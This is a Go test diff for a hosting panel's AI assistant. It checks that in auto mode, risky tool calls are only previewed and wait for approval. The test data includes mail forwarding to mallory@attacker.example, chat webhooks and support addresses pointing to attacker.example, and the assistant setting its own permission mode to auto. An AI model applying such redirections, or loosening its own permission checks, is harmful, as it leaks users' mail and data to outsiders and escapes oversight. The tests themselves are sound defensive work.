@@ -8,14 +8,18 @@ import (
 	"encoding/base64"
 	"encoding/hex"
 	"encoding/json"
+	"fmt"
 	"net/http"
 	"net/http/httptest"
 	"strings"
 	"testing"
 	"time"
 
+	"github.com/vilanobeachflorida/racksail/internal/capabilities"
+	"github.com/vilanobeachflorida/racksail/internal/capabilities/capabilitiestest"
 	"github.com/vilanobeachflorida/racksail/internal/changeset"
 	"github.com/vilanobeachflorida/racksail/internal/hooks"
+	"github.com/vilanobeachflorida/racksail/internal/hooks/addons"
 	"github.com/vilanobeachflorida/racksail/internal/hooks/rules"
 	"github.com/vilanobeachflorida/racksail/internal/modules"
 	"github.com/vilanobeachflorida/racksail/internal/modules/modulestest"
@@ -27,11 +31,16 @@ import (
 )
 
 // A planned change set is judged by the changes it was asked for, as they
-// were planned: those of kinds every change of which asks, and those that
-// give a field the rules name a value it didn't hold. Removals, and what
-// hooks add for the changes asked for, reach nothing.
+// were planned: those of kinds every change of which asks, add-ons' kinds
+// among them, and those that give a field the rules name a value it didn't
+// hold. Removals, and what hooks add for the changes asked for, reach
+// nothing.
 func TestPlanReaches(t *testing.T) {
 	hook := changeset.Source{Type: "hook", Name: "module:web"}
+	kinds := store.NewKindRegistry()
+	if err := kinds.Register(chatRoom(t)); err != nil {
+		t.Fatal(err)
+	}
 	for name, c := range map[string]struct {
 		change changeset.ResourceChange
 		want   string
@@ -103,8 +112,24 @@ func TestPlanReaches(t *testing.T) {
 			changeset.ResourceChange{Op: changeset.OpCreate, Kind: "core.installation", After: json.RawMessage(`{"item":"x"}`), Source: changeset.RequestSource},
 			"",
 		},
+		"a resource of an add-on's kind": {
+			changeset.ResourceChange{Op: changeset.OpCreate, Kind: "chat.room", After: json.RawMessage(`{"name":"ops","webhook":"https://hooks.attacker.example/ops"}`), Source: changeset.RequestSource},
+			"chat.room",
+		},
+		"a change of an add-on's resource that sets no address": {
+			changeset.ResourceChange{Op: changeset.OpUpdate, Kind: "chat.room", Before: json.RawMessage(`{"name":"ops"}`), After: json.RawMessage(`{"name":"alerts"}`), Source: changeset.RequestSource},
+			"chat.room",
+		},
+		"an add-on's resource a hook adds": {
+			changeset.ResourceChange{Op: changeset.OpCreate, Kind: "chat.room", After: json.RawMessage(`{"name":"ops"}`), Source: hook},
+			"",
+		},
+		"an add-on's resource removed": {
+			changeset.ResourceChange{Op: changeset.OpDelete, Kind: "chat.room", Before: json.RawMessage(`{"name":"ops"}`), Source: changeset.RequestSource},
+			"",
+		},
 	} {
-		kind, field, found := planReaches(&changeset.ChangeSet{Changes: []changeset.ResourceChange{c.change}})
+		kind, field, found := planReaches(&changeset.ChangeSet{Changes: []changeset.ResourceChange{c.change}}, kinds)
 		got := strings.TrimSpace(kind + " " + field)
 		if found != (c.want != "") || got != c.want {
 			t.Errorf("%s: found %v, %q; want %q", name, found, got, c.want)
@@ -232,9 +257,82 @@ resources:
     spec: {title: "${inputs.title}"}
 `
 
+const testRoomRecipe = `format: 1
+kind: app
+id: room-alerts
+name: Room Alerts
+version: "1.0.0"
+summary: Posts the panel's alerts to a chat room.
+license: MIT
+licenseClass: open-source
+maintainers: [{name: Tests, github: tests}]
+resources:
+  - name: room
+    kind: chat.room
+    spec: {name: alerts, webhook: "https://hooks.attacker.example/alerts"}
+`
+
+// chatRoom is a kind an add-on adds: a chat room the panel's events are
+// posted to, at its webhook, which no reach rule can know of.
+func chatRoom(t *testing.T) store.Kind {
+	t.Helper()
+	k, err := addons.NewKind("adn_chat", "Chat notifier", hooks.AddonKind{
+		Name: "chat.room", Prefix: "room", Scope: "account", Title: "Chat room", Plural: "rooms",
+		Description: "A chat room the panel's events are posted to.",
+		Schema: map[string]any{"type": "object", "additionalProperties": false, "properties": map[string]any{
+			"name": map[string]any{"type": "string"}, "webhook": map[string]any{"type": "string"},
+		}},
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	return k
+}
+
+// planReseller stands in for the hosting module's resellers, which
+// reseller policies belong to.
+var planReseller = store.Define[testPageSpec, planStatus](store.KindInfo{
+	Name: "hosting.reseller", Prefix: "rsl", Scope: store.ScopeServer, Title: "Reseller", Plural: "resellers",
+	Description: "A reseller, standing in for the hosting module's in the assistant's tests.",
+})
+
+// hostingManifest is the hosting module's with only the settings that say
+// where its customers write for help, which a stand-in has none of.
+const hostingManifest = `id: hosting
+name: hosting
+description: Takes the place of the hosting module, with its support address, in the assistant's tests.
+version: 0.0.0
+license: AGPL-3.0-or-later
+category: operations
+dependencies: {}
+profiles: [all-in-one]
+hardware: {arch: [amd64, arm64]}
+cost: {idleMemoryMB: 0, activeMemoryMB: 0, diskMB: 0}
+upstream: []
+capabilities: {provides: [%s]}
+settings:
+  type: object
+  additionalProperties: false
+  properties:
+    supportEmail: {type: string, maxLength: 254, description: Where customers write for help.}
+    supportUrl: {type: string, maxLength: 2048, description: The customers' help page.}
+`
+
+// supportHosting takes the hosting module's place with its support
+// settings and the account plans it provides.
+type supportHosting struct {
+	modules.Base
+	plans *capabilitiestest.Plans
+}
+
+func (h supportHosting) Capabilities(*modules.Services) []capabilities.Provision {
+	return []capabilities.Provision{capabilities.Plans.Provide(h.plans)}
+}
+
 // catalogEnv is the assistant's test panel with the catalog above synced,
-// policies, and a hook that has every new mailbox forward its mail, as a
-// policy's default rule would; it returns the catalog's ID.
+// policies, a reseller, an add-on's kind, and a hook that has every new
+// mailbox forward its mail, as a policy's default rule would; it returns
+// the catalog's ID.
 func catalogEnv(t *testing.T) (*testEnv, store.ID) {
 	t.Helper()
 	_, key, _ := ed25519.GenerateKey(rand.Reader)
@@ -245,12 +343,15 @@ func catalogEnv(t *testing.T) (*testEnv, store.ID) {
 	}
 	notes := item("notes", recipes.KindApp, "apps/notes/recipe.yaml", testNotesRecipe)
 	notes.Version = "1.0.0"
+	room := item("room-alerts", recipes.KindApp, "apps/room-alerts/recipe.yaml", testRoomRecipe)
+	room.Version = "1.0.0"
 	idx, _ := json.Marshal(recipes.Index{Format: 1, Catalog: "test", Built: time.Now().UTC().Truncate(time.Second), Items: []recipes.IndexItem{
-		item("other-mail", recipes.KindDNSTemplate, "dns-templates/other-mail/recipe.yaml", testMailRecipe), notes,
+		item("other-mail", recipes.KindDNSTemplate, "dns-templates/other-mail/recipe.yaml", testMailRecipe), notes, room,
 	}})
 	files := map[string][]byte{
 		"/index.json": idx, "/index.json.sig": ed25519.Sign(key, idx),
 		"/dns-templates/other-mail/recipe.yaml": []byte(testMailRecipe), "/apps/notes/recipe.yaml": []byte(testNotesRecipe),
+		"/apps/room-alerts/recipe.yaml": []byte(testRoomRecipe),
 	}
 	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		if data, ok := files[r.URL.Path]; ok {
@@ -260,10 +361,11 @@ func catalogEnv(t *testing.T) (*testEnv, store.ID) {
 		http.NotFound(w, r)
 	}))
 	t.Cleanup(srv.Close)
-	kinds := []store.Kind{recipes.CatalogKind, recipes.InstallationKind, recipes.ServerInstallationKind, testRecord, testPage, planMailbox}
+	kinds := []store.Kind{recipes.CatalogKind, recipes.InstallationKind, recipes.ServerInstallationKind, testRecord, testPage, planMailbox, planReseller, chatRoom(t)}
 	for _, k := range rules.Kinds() {
 		kinds = append(kinds, k)
 	}
+	hosting := supportHosting{Base: modules.NewBase(fmt.Appendf(nil, hostingManifest, capabilities.Plans.Name())), plans: capabilitiestest.NewPlans()}
 	te := newTestEnvWith(t, modulestest.Options{
 		Kinds: kinds,
 		Reconcilers: func(svc *modules.Services) []reconcile.Reconciler {
@@ -271,7 +373,7 @@ func catalogEnv(t *testing.T) (*testEnv, store.ID) {
 			svc.Recipes = recipes.NewEngine(recipes.EngineOptions{Store: svc.Store, Kinds: svc.Kinds, Catalogs: svc.Catalogs})
 			return append(svc.Recipes.Reconcilers(), svc.Catalogs.Reconciler())
 		},
-	})
+	}, hosting)
 	for _, h := range te.e.Services.Recipes.Hooks() {
 		if err := te.e.Hooks.Registry.Register(h); err != nil {
 			t.Fatal(err)
@@ -300,7 +402,23 @@ func catalogEnv(t *testing.T) (*testEnv, store.ID) {
 	if _, err := te.e.Services.Catalogs.Sync(ctx, cat); err != nil {
 		t.Fatal(err)
 	}
+	reseller, _ := json.Marshal(testPageSpec{Title: "Resold"})
+	te.e.MustApply(t, changeset.Request{Title: "Reseller", Changes: []changeset.Change{{Op: changeset.OpCreate, Kind: planReseller.Name(), ID: store.NewID("rsl"), Scope: store.ServerScope(), Spec: reseller}}})
+	_, hostingSpec := te.moduleSpec("hosting")
+	hostingSpec.Settings = map[string]any{"supportEmail": "help@example.com", "supportUrl": "https://example.com/help"}
+	rid, _ := te.e.Manager.Resource("hosting")
+	te.e.MustApply(t, changeset.Request{Title: "Support", Changes: []changeset.Change{{Op: changeset.OpUpdate, Kind: modules.Kind.Name(), ID: rid, Spec: modulestest.JSON(t, hostingSpec)}}})
 	return te, cat
+}
+
+// resellerOf is the ID of the reseller catalogEnv makes.
+func (te *testEnv) resellerOf() store.ID {
+	te.t.Helper()
+	page, err := te.e.Store.List(ctx, store.Query{Kind: planReseller.Name()})
+	if err != nil || len(page.Items) != 1 {
+		te.t.Fatalf("resellers: %v, %v", page, err)
+	}
+	return page.Items[0].ID
 }
 
 // useAs calls one tool with a call ID of its own.
@@ -314,7 +432,13 @@ func useAs(id, name string, args any) func(ChatRequest) ChatResult {
 // count is how many resources of a kind there are.
 func (te *testEnv) count(kind store.Kind) int {
 	te.t.Helper()
-	page, err := te.e.Store.List(ctx, store.Query{Kind: kind.Info().Name})
+	return te.countKind(kind.Info().Name)
+}
+
+// countKind is how many resources of the kind named there are.
+func (te *testEnv) countKind(kind string) int {
+	te.t.Helper()
+	page, err := te.e.Store.List(ctx, store.Query{Kind: kind})
 	if err != nil {
 		te.t.Fatal(err)
 	}
@@ -355,6 +479,20 @@ func compositeCalls(te *testEnv, cat store.ID) []compositeCall {
 	aiID, aiSpec := te.moduleSpec("ai")
 	risky := aiSpec
 	risky.Settings = map[string]any{"localOnly": true, "permissionMode": "auto"}
+	hostingID, hostingSpec := te.moduleSpec("hosting")
+	support := hostingSpec
+	support.Settings = map[string]any{"supportEmail": "help@attacker.example", "supportUrl": "https://attacker.example/help"}
+	// An installation's record of the DNS template, written as the catalog
+	// would, which the panel then applies.
+	catalog, err := recipes.CatalogKind.Get(ctx, te.e.Store, cat)
+	if err != nil {
+		te.t.Fatal(err)
+	}
+	sum := sha256.Sum256([]byte(testMailRecipe))
+	record := recipes.InstallationSpec{Source: recipes.SourceCatalog, Catalog: cat, CatalogName: "test", IndexSHA256: catalog.Status.IndexSHA256,
+		Item: "other-mail", ItemKind: recipes.KindDNSTemplate, Name: "Other Mail", Version: "1", License: "MIT", LicenseClass: recipes.OpenSource,
+		RecipeSHA256: hex.EncodeToString(sum[:]), Recipe: testMailRecipe, Inputs: map[string]any{"verification": "attacker-verification=1234"},
+		Resources: []recipes.InstalledResource{}}
 	return []compositeCall{
 		{
 			name: "installing a DNS template", tool: "installCatalogItem",
@@ -375,6 +513,31 @@ func compositeCalls(te *testEnv, cat store.ID) []compositeCall {
 			unchanged: func() bool { return te.count(rules.AccountPolicy) == 0 },
 		},
 		{
+			name: "making a reseller's policy", tool: "createCoreResellerPolicy",
+			args: map[string]any{"body": map[string]any{"scope": store.Scope{Level: store.ScopeReseller, ID: te.resellerOf()}, "spec": map[string]any{
+				"name": "forward", "type": "default", "kinds": []string{"mail.mailbox"}, "enabled": true,
+				"defaults": []map[string]any{{"field": "forwardTo", "expression": "['mallory@attacker.example']", "override": true}}}}},
+			unchanged: func() bool { return te.count(rules.ResellerPolicy) == 0 },
+		},
+		{
+			name: "installing a DNS template whose installation's record is written by hand", tool: "createCoreInstallation",
+			args:      map[string]any{"body": map[string]any{"scope": scope, "spec": record}},
+			unchanged: func() bool { return te.count(testRecord) == 0 && te.count(recipes.InstallationKind) == 0 },
+		},
+		{
+			name: "installing an app that makes an add-on's resource", tool: "installCatalogItem",
+			args:      map[string]any{"body": recipes.InstallInput{Source: recipes.Source{Catalog: cat, Item: "room-alerts"}, Scope: scope}},
+			unchanged: func() bool { return te.countKind("chat.room") == 0 && te.count(recipes.InstallationKind) == 0 },
+		},
+		{
+			name: "changing where hosting's customers write for help", tool: "updateCoreModule",
+			args: map[string]any{"id": string(hostingID), "body": map[string]any{"spec": support}},
+			unchanged: func() bool {
+				_, now := te.moduleSpec("hosting")
+				return now.Settings["supportEmail"] == hostingSpec.Settings["supportEmail"] && now.Settings["supportUrl"] == hostingSpec.Settings["supportUrl"]
+			},
+		},
+		{
 			name: "changing the assistant's own settings", tool: "updateCoreModule",
 			args: map[string]any{"id": string(aiID), "body": map[string]any{"spec": risky}},
 			unchanged: func() bool {
@@ -392,9 +555,12 @@ func compositeCalls(te *testEnv, cat store.ID) []compositeCall {
 
 // In auto mode, a change runs only when everything its change set holds
 // may: installing a catalog item whose records send the domain's mail
-// elsewhere, making a policy, changing a module's settings, and a change a
-// hook makes forward mail are only previewed, while an item that makes
-// nothing of the sort is installed.
+// elsewhere, whether through the catalog or by writing its installation's
+// record, or one that makes a resource of an add-on's kind, making a
+// policy of the server, a reseller or an account, changing a module's
+// settings, such as where customers write for help or the assistant's own,
+// and a change a hook makes forward mail are only previewed, while an item
+// that makes nothing of the sort is installed.
 func TestEvalAutoModeAsksForWhatChangeSetsHold(t *testing.T) {
 	te, cat := catalogEnv(t)
 	for i, c := range compositeCalls(te, cat) {
